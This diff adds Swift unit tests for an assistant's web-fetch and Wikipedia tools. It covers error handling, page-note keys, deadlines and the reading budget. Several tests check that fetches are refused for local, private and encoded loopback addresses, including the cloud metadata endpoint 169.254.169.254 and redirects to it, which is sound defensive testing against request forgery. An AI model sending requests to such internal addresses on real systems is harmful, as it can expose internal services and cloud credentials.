+        WebStub.serve(["river.example": WebStub.Page(
+            body: "<p>The river floods in May.</p>")])
+        let memo = TurnMemo()
+        let url = "https://river.example/r"
+        memo.noteQuery("the bridges")
+        memo.notePage(url, "The trout and the eel live here.",
+                      cut: "the fish")
+        let next = await WebTools().execute(
+            "fetch_url", [ToolArg(name: "url", value: url),
+                          ToolArg(name: "offset", value: "10")], turn(memo))
+        _ = WebStub.close()
+        SearchProvider.parallel.set(on)
+        XCTAssertEqual(next.text, "and the eel live here.")
+    }
+
+    func testAnHTTPErrorStatusIsAnErrorAndIsNotKept() async {
+        WebStub.serve([
+            "bad.example": WebStub.Page(
+                status: 503, body: "<p>Service Unavailable</p>"),
+            "simple.wikipedia.org": WebStub.Page(
+                status: 429, body: "<p>Too many requests</p>"),
+        ])
+        let memo = TurnMemo()
+        let url = "https://bad.example/page"
+        let page = await Tools.fetch(url, limit: 1000, offset: 0, turn(memo))
+        let wiki = await Tools.wikipediaQuery("dark matter", simple: true)
+        let news = await Tools.news(nil)
+        _ = WebStub.close()
+        for out in [page, wiki, news] {
+            XCTAssertEqual(out.status, .failed, out.text)
+            XCTAssertTrue(out.text.hasPrefix("error"), out.text)
+            XCTAssertNil(out.note)
+        }
+        XCTAssertTrue(page.text.contains("503"), page.text)
+        XCTAssertNil(memo.page(for: url))
+    }
+
+    private func pageId(_ name: String,
+                        _ pairs: [(String, String)]) -> String? {
+        let args = pairs.map { key, value in ToolArg(name: key, value: value) }
+        let lookup = name == "fetch_url" ? Tools.keptPage : Tools.keptArticle
+        return lookup(args, ToolContext()).ids.first
+    }
+
+    func testAPageNoteIsKeyedByWhatTheCallDependsOn() {
+        let wiki = "wikipedia_query"
+        let c = pageId(wiki, [("query", "C")])
+        XCTAssertNotNil(c)
+        XCTAssertNotEqual(c, pageId(wiki, [("query", "C++")]))
+        XCTAssertNotEqual(c, pageId(wiki, [("query", "C#")]))
+        let simple = pageId(wiki, [("query", "dark matter")])
+        XCTAssertEqual(simple, pageId(wiki, [("query", " Dark Matter "),
+                                             ("simple", "true")]))
+        XCTAssertNotEqual(simple, pageId(wiki, [("query", "dark matter"),
+                                                ("simple", "false")]))
+        let url = "https://example.com/river"
+        let whole = Tools.pageId(url)
+        let fish = Tools.pageId(url, cut: "the fish")
+        XCTAssertNotEqual(whole, fish)
+        XCTAssertEqual(fish, Tools.pageId(url, cut: " The Fish "))
+        XCTAssertNotEqual(fish, Tools.pageId(url, cut: "the floods"))
+    }
+
+    func testTheKeyHoldsTheObjectiveOnlyOfAPageCutForIt() {
+        let memo = TurnMemo()
+        memo.notePage("a", "whole text")
+        memo.notePage("b", "the parts about fish", cut: "the fish")
+        XCTAssertNil(memo.cut(for: "a"))
+        XCTAssertEqual(memo.cut(for: "b"), "the fish")
+        let url = "https://example.com/r"
+        let args = [ToolArg(name: "url", value: url),
+                    ToolArg(name: "objective", value: "the floods")]
+        let on = SearchProvider.parallel.on
+        SearchProvider.parallel.set(true)
+        let cut = Tools.keptPage(args, ToolContext()).ids
+        SearchProvider.parallel.set(false)
+        let plain = Tools.keptPage(args, ToolContext()).ids
+        SearchProvider.parallel.set(on)
+        XCTAssertEqual(cut, [Tools.pageId(url, cut: "the floods"),
+                             Tools.pageId(url)])
+        XCTAssertEqual(plain, [Tools.pageId(url)])
+    }
+
+    private static let localURLs = [
+        "http://localhost:11434/api/tags", "http://LOCALHOST/",
+        "http://127.0.0.1/", "http://127.1:8080/x", "http://2130706433/",
+        "http://0x7f.0.0.1/", "http://0.0.0.0/", "http://10.0.0.5/",
+        "http://172.16.0.1/", "http://172.31.255.254/",
+        "http://192.168.1.1/status", "http://169.254.169.254/latest",
+        "http://100.64.0.1/", "http://[::1]/", "http://[fe80::1]/",
+        "http://[fd00::5]/", "http://[::ffff:192.168.1.1]/",
+        "http://printer.local/", "https://nas.local./x", "localhost.",
+    ]
+
+    func testFetchRefusesALocalAddress() async {
+        WebStub.serve(["*": WebStub.Page(body: "<p>the secret page</p>")])
+        var answers: [String] = []
+        for url in ToolsTests.localURLs {
+            answers.append(
+                await Tools.fetch(url, limit: 1000, offset: 0).text)
+        }
+        let open = await Tools.fetch("http://172.32.0.1/", limit: 1000,
+                                     offset: 0).text
+        let asked = WebStub.close()
+        for (url, answer) in zip(ToolsTests.localURLs, answers) {
+            XCTAssertTrue(answer.hasPrefix("error"), url + ": " + answer)
+        }
+        XCTAssertTrue(open.contains("the secret page"), open)
+        XCTAssertEqual(asked, ["172.32.0.1"])
+    }
+
+    func testFetchRefusesARedirectToALocalAddress() async {
+        WebStub.serve([
+            "public.example": WebStub.Page(
+                status: 302, location: "http://169.254.169.254/latest"),
+            "moved.example": WebStub.Page(
+                status: 301, location: "https://there.example/x"),
+            "there.example": WebStub.Page(body: "<p>the page moved here</p>"),
+            "*": WebStub.Page(body: "<p>the secret page</p>"),
+        ])
+        let refused = await Tools.fetch("https://public.example/a",
+                                        limit: 1000, offset: 0).text
+        let followed = await Tools.fetch("https://moved.example/a",
+                                         limit: 1000, offset: 0).text
+        let asked = WebStub.close()
+        XCTAssertTrue(refused.hasPrefix("error"), refused)
+        XCTAssertTrue(followed.contains("the page moved here"), followed)
+        XCTAssertEqual(asked,
+                       ["public.example", "moved.example", "there.example"])
+    }
+
+    func testANetworkToolEndsAtItsDeadline() async {
+        WebStub.serve(["slow.example": WebStub.Page(body: "<p>late</p>",
+                                                    seconds: 3)])
+        let runner = WebTools(seconds: 0.3)
+        let began = Date()
+        let out = await runner.execute(
+            "fetch_url", [ToolArg(name: "url",
+                                  value: "https://slow.example/a")])
+        let took = Date().timeIntervalSince(began)
+        _ = WebStub.close()
+        XCTAssertEqual(out.status, .failed, out.text)
+        XCTAssertLessThan(took, 2)
+    }
+
+    func testANoteToolFindsAnArgumentByItsAlias() {
+        let args = [ToolArg(name: "q", value: "tomatoes")]
+        XCTAssertEqual(MemoryTools.arg(args, "query"), "tomatoes")
+        XCTAssertNil(MemoryTools.arg(args, "id"))
+        XCTAssertEqual(pageId("fetch_url", [("link", "a.com/x")]),
+                       pageId("fetch_url", [("url", "a.com/x")]))
+    }
+
+    func testOnlyAFailedResultIsCalledFailed() {
+        for kept in ["No Doubt is an American rock band from Anaheim.",
+                     "Article 5 of the treaty says that an attack on one "
+                        + "is an attack on all.",
+                     "Wikipedia -- article \"No Doubt\":\nNo Doubt is a "
+                        + "rock band."] {
+            XCTAssertFalse(MemoryTools.pageFailed(kept), kept)
+        }
+        for failed in ["No Wikipedia article matches \"zzqx\". Try a "
+                        + "shorter topic name, or web_search",
+                       "No Simple English Wikipedia article matches \"q\".",
+                       "Article \"X\" was already retrieved in this turn",
+                       "This exact page (offset 0) was already fetched",
+                       Tools.enoughRead.text, "error: fetch failed"] {
+            XCTAssertTrue(MemoryTools.pageFailed(failed), failed)
+        }
+    }
+
+    func testAPageNoteHoldsTheWholeTextAndItsTitleIsTheAddress() async {
+        let url = "https://example.com/quotes"
+        let body = "He said \"hello\" and she said \"goodbye\"."
+        WebStub.serve(["example.com": WebStub.Page(
+            body: "<p>" + body + "</p>")])
+        let out = await Tools.fetch(url, limit: 10, offset: 0)
+        _ = WebStub.close()
+        XCTAssertEqual(out.note?.title, url)
+        XCTAssertEqual(out.note?.source, url)
+        XCTAssertEqual(out.note?.body, body)
+        XCTAssertEqual(out.note?.id, Tools.pageId(url))
+        XCTAssertEqual(out.next, "10")
+    }
+
+    func testAnErrorResultSpendsNoReadingBudget() async {
+        let context = ToolContext()
+        let room = context.budget.room
+        WebStub.serve(["down.example": WebStub.Page(fails: true)])
+        let out = await WebTools().execute(
+            "fetch_url", [ToolArg(name: "url",
+                                  value: "https://down.example/a")], context)
+        _ = WebStub.close()
+        XCTAssertEqual(out.status, .failed, out.text)
+        XCTAssertEqual(context.budget.room, room)
+    }
+
+    func testTheArgumentsOfAJSONCallComeInOneOrder() {
+        let names = ["h", "b", "f", "a", "g", "c", "e", "d"]
+        let body = names.map { name in "\"" + name + "\":\"1\"" }
+            .joined(separator: ",")
+        let call = Tools.parse(
+            Substring("{\"name\":\"t\",\"arguments\":{" + body + "}}"))
+        XCTAssertEqual(call?.params.map { p in p.name }, names.sorted())
+    }
+
+    func testALocalHostIsKnownByItsNameOrItsLiteralAddress() {
+        for host in ["0177.0.0.1", "::", "fe80::1%en0", "0:0:0:0:0:0:0:1",
+                     "::ffff:7f00:1", "a.localhost", "[::1]"] {
+            XCTAssertTrue(Tools.localHost(host), host)
+        }
+        for host in ["example.com", "8.8.8.8", "1.1.1.1", "11.0.0.1",
+                     "2001:4860:4860::8888", "localhost.example.com",
+                     "local", "100.128.0.1", "192.169.1.1", "169.253.1.1",
+                     "::ffff:8.8.8.8", "1e100.net", "2606:4700::1111"] {
+            XCTAssertFalse(Tools.localHost(host), host)
+        }
     }
 }
